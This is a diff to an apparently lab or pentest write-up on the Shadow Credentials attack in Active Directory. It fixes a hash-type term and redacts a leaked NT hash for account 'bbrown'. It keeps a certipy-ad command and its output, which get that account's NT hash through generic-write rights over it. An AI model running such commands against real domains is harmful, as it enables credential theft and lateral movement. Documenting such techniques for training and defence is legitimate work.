@@ -1004,7 +1004,7 @@ Session completed
 
 ### Shadow Credentials
 
-* Using this attack we can get `NTLM` hash of the account which we have `generic write` permission over
+* Using this attack we can get `NT` hash of the account which we have `generic write` permission over
 
 ```
 certipy-ad shadow auto -u jtrueblood -p <REDACTED> -account bbrown -dc-ip 10.1.25.167
@@ -1032,5 +1032,5 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 [*] Trying to retrieve NT hash for 'bbrown'
 [*] Restoring the old Key Credentials for 'bbrown'
 [*] Successfully restored the old Key Credentials for 'bbrown'
-[*] NT hash for 'bbrown': 259745cb123a52aa2e693aaacca2db52
+[*] NT hash for 'bbrown': <REDACTED>
 ```
